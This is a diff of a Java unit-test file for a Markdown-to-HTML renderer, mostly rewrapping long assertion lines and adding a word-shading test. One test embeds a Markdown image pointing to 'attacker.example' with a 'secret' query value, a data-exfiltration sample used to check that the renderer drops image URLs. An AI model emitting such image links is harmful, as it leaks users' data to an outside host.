@@ -1,5 +1,6 @@
 package dev.marregui.comando.ui.kit.text;
 
+import java.util.ArrayList;
 import java.util.List;
 import java.util.Map;
 import java.util.Set;
@@ -45,7 +46,8 @@ class MarkdownHtmlTest {
         assertThat(MarkdownHtml.render("## 3. Decisions")).contains("<h2 id=\"3-decisions\">3. Decisions</h2>");
         assertThat(MarkdownHtml.render("# The `LocalImages` class")).contains("<h1 id=\"the-localimages-class\">");
         assertThat(MarkdownHtml.render("### **Bold** _it_ [a link](x.md)")).contains("<h3 id=\"bold-it-a-link\">");
-        assertThat(MarkdownHtml.render("## Café & crème: what's left?")).as("letters of any language kept, each space a hyphen")
+        assertThat(MarkdownHtml.render("## Café & crème: what's left?"))
+                .as("letters of any language kept, each space a hyphen")
                 .contains("id=\"café--crème-whats-left\"");
         assertThat(MarkdownHtml.render("## snake_case and kebab-case")).contains("id=\"snake_case-and-kebab-case\"");
         assertThat(MarkdownHtml.render("Setext title\n============")).contains("<h1 id=\"setext-title\">");
@@ -53,7 +55,8 @@ class MarkdownHtmlTest {
                 .contains("id=\"a\"", "id=\"a-1\"", "id=\"a-1-1\"", "id=\"a-2\"");
         assertThat(MarkdownHtml.render("## Notes", null, MarkdownHtml.Pictures.NONE)).as("every renderer")
                 .contains("id=\"notes\"");
-        assertThat(MarkdownHtml.render("## Notes")).as("ids count from the top of each document").contains("id=\"notes\"");
+        assertThat(MarkdownHtml.render("## Notes")).as("ids count from the top of each document")
+                .contains("id=\"notes\"");
         assertThat(MarkdownHtml.render("a paragraph")).doesNotContain("id=");
     }
 
@@ -61,7 +64,8 @@ class MarkdownHtmlTest {
     /// leaks.
     @Test
     void anImageBecomesItsAltTextAndItsUrlIsNotRendered() {
-        final String html = MarkdownHtml.render("Plan ![status of <b>x</b>](https://attacker.example/p.png?d=secret) done");
+        final String html =
+                MarkdownHtml.render("Plan ![status of <b>x</b>](https://attacker.example/p.png?d=secret) done");
         assertThat(html).doesNotContain("<img").doesNotContain("attacker.example").contains("<i>status of x</i>");
     }
 
@@ -92,7 +96,8 @@ class MarkdownHtmlTest {
     /// A Markdown link renders as an anchor with its target.
     @Test
     void linksStayLinks() {
-        assertThat(MarkdownHtml.render("[docs](https://example.org/a)")).contains("href=\"https://example.org/a\">docs</a>");
+        assertThat(MarkdownHtml.render("[docs](https://example.org/a)"))
+                .contains("href=\"https://example.org/a\">docs</a>");
     }
 
     /// Marked lines shade their paragraph, list item, table cells and code block in the added colour and a marked word
@@ -100,38 +105,77 @@ class MarkdownHtmlTest {
     /// render as before.
     @Test
     void marksShadeTheChangedBlocksAndTheirChangedWordsAsAComparisonDoes() {
-        final String md = "# Title\n\nFirst para.\n\nSecond para has words.\n\n- a\n- b\n\n| x | y |\n|---|---|\n| 1 | 2 |\n\n```java\nint x;\n```\n";
+        final String md =
+                "# Title\n\nFirst para.\n\nSecond para has words.\n\n- a\n- b\n\n| x | y |\n|---|---|\n| 1 | 2 |\n\n"
+                + "```java\nint x;\n```\n";
         final int word = md.indexOf("words");
-        final MarkdownHtml.Marks marks = new MarkdownHtml.Marks(Set.of(4, 7, 11, 14), List.of(new int[] {word, word + 5}), true);
+        final MarkdownHtml.Marks marks = new MarkdownHtml.Marks(Set.of(4, 7, 11, 14),
+                List.of(new int[] {word, word + 5}), true);
         final String html = MarkdownHtml.render(md, null, MarkdownHtml.Pictures.NONE, marks);
         final String line = "background-color: " + Theme.hex(Theme.content().added);
         final String strong = "background-color: " + Theme.hex(Theme.content().addedWord);
-        assertThat(html).contains("<p style=\"" + line + "\">Second para has <span style=\"" + strong + "\">words</span>.</p>")
+        assertThat(html)
+                .contains("<p style=\"" + line + "\">Second para has <span style=\"" + strong + "\">words</span>.</p>")
                 .contains("<li style=\"" + line + "\">b</li>", "<li>a</li>", "<p>First para.</p>", ">Title</h1>")
                 .contains("<td style=\"" + line + "\">1</td>", "<td style=\"" + line + "\">2</td>")
                 .contains("<pre class=\"code\" style=\"" + line + "\">");
 
-        final String older = MarkdownHtml.render("Gone\n", null, MarkdownHtml.Pictures.NONE, new MarkdownHtml.Marks(Set.of(0), List.of(), false));
-        assertThat(older).as("the older side in red").contains("<p style=\"background-color: " + Theme.hex(Theme.content().removed) + "\">Gone</p>");
+        final String older = MarkdownHtml.render("Gone\n", null, MarkdownHtml.Pictures.NONE,
+                new MarkdownHtml.Marks(Set.of(0), List.of(), false));
+        assertThat(older).as("the older side in red")
+                .contains("<p style=\"background-color: " + Theme.hex(Theme.content().removed) + "\">Gone</p>");
         assertThat(MarkdownHtml.render(md, null, MarkdownHtml.Pictures.NONE, MarkdownHtml.Marks.NONE))
                 .as("no marks: as ever").isEqualTo(MarkdownHtml.render(md));
     }
+
+    /// Over 300 paragraphs, each with a bold word that splits its text in runs, every changed word is shaded where it
+    /// stands: a word a run, one across two runs, one that overlaps the word before it (left plain), and one between
+    /// two paragraphs that touches neither.
+    @Test
+    void everyChangedWordOfALongTextIsShadedWhereItStands() {
+        final StringBuilder md = new StringBuilder();
+        final StringBuilder expected = new StringBuilder();
+        final List<int[]> words = new ArrayList<>();
+        final String on = "<span style=\"background-color: " + Theme.hex(Theme.content().addedWord) + "\">";
+        final String off = "</span>";
+        for (int i = 0; i < 300; i++) {
+            final int at = md.length();
+            md.append("one two **three** four five\n\n");
+            words.add(new int[] {at, at + 3});
+            words.add(new int[] {at + 2, at + 5});
+            words.add(new int[] {at + 13, at + 22});
+            words.add(new int[] {at + 23, at + 27});
+            words.add(new int[] {at + 27, at + 29});
+            expected.append("<p>").append(on).append("one").append(off).append(" two <strong>thr")
+                    .append(on).append("ee").append(off).append("</strong>")
+                    .append(on).append(" four").append(off).append(' ')
+                    .append(on).append("five").append(off).append("</p>\n");
+        }
+        final MarkdownHtml.Marks marks = new MarkdownHtml.Marks(Set.of(), words, true);
+        assertThat(MarkdownHtml.render(md.toString(), null, MarkdownHtml.Pictures.NONE, marks))
+                .isEqualTo(expected.toString());    }
 
     /// Bare URLs and `[[note]]`/`[[note#h|label]]` in text become anchors, the URL without its trailing period, and no
     /// brackets remain.
     @Test
     void webAddressesAndNoteLinksInTextAreLinks() {
-        final String html = MarkdownHtml.render("See [[feedback-verification-discipline]], [[notes#setup|the setup]] and https://example.org/a.");
-        assertThat(html).contains("<a href=\"comando-note:feedback-verification-discipline\">feedback-verification-discipline</a>",
-                "<a href=\"comando-note:notes#setup\">the setup</a>", "href=\"https://example.org/a\">https://example.org/a</a>.");
+        final String html = MarkdownHtml.render(
+                "See [[feedback-verification-discipline]], [[notes#setup|the setup]] and https://example.org/a.");
+        assertThat(html)
+                .contains("<a href=\"comando-note:feedback-verification-discipline\">"
+                                + "feedback-verification-discipline</a>",
+                        "<a href=\"comando-note:notes#setup\">the setup</a>",
+                        "href=\"https://example.org/a\">https://example.org/a</a>.");
         assertThat(html).doesNotContain("[[");
     }
 
     /// A URL that is a link's text, and note or URL text in inline code or a fence, are not linked.
     @Test
     void textInALinkOrCodeStaysAsWritten() {
-        assertThat(MarkdownHtml.render("[https://a.b/c](https://x.y)")).contains("href=\"https://x.y\"").doesNotContain("href=\"https://a.b/c\"");
-        assertThat(MarkdownHtml.render("`[[name]]` and `https://a.b`")).contains("<code>[[name]]</code>").doesNotContain("<a ");
+        assertThat(MarkdownHtml.render("[https://a.b/c](https://x.y)")).contains("href=\"https://x.y\"")
+                .doesNotContain("href=\"https://a.b/c\"");
+        assertThat(MarkdownHtml.render("`[[name]]` and `https://a.b`")).contains("<code>[[name]]</code>")
+                .doesNotContain("<a ");
         assertThat(MarkdownHtml.render("```\n[[name]]\n```")).doesNotContain("<a ");
     }
 
@@ -152,8 +196,11 @@ class MarkdownHtmlTest {
                 """;
         final String html = MarkdownHtml.render(memory);
         assertThat(html).doesNotContain("<h2", "<hr");
-        assertThat(html).contains("<td class=\"front-key\" valign=\"top\">name</td><td class=\"front-value\">reference-video-transcripts</td>",
-                "metadata.type", "<a href=\"comando-note:feedback-ui-requests\">feedback-ui-requests</a>", "<p>Proven 2026-10-22.</p>");
+        assertThat(html)
+                .contains("<td class=\"front-key\" valign=\"top\">name</td>"
+                                + "<td class=\"front-value\">reference-video-transcripts</td>",
+                        "metadata.type", "<a href=\"comando-note:feedback-ui-requests\">feedback-ui-requests</a>",
+                        "<p>Proven 2026-10-22.</p>");
         assertThat(html.indexOf("front-key")).as("the facts come first").isLessThan(html.indexOf("Proven"));
     }
 
@@ -210,7 +257,8 @@ class MarkdownHtmlTest {
     @Test
     void aComparedTextWithFrontMatterShadesTheSameLines() {
         final String text = "---\nname: x\n---\n\nfirst\n\nsecond\n";
-        final String html = MarkdownHtml.render(text, null, MarkdownHtml.Pictures.NONE, new MarkdownHtml.Marks(Set.of(6), List.of(), true));
+        final String html = MarkdownHtml.render(text, null, MarkdownHtml.Pictures.NONE,
+                new MarkdownHtml.Marks(Set.of(6), List.of(), true));
         assertThat(html).containsPattern("<p style=\"background-color: [^\"]+\">second</p>").contains("<p>first</p>");
     }
 
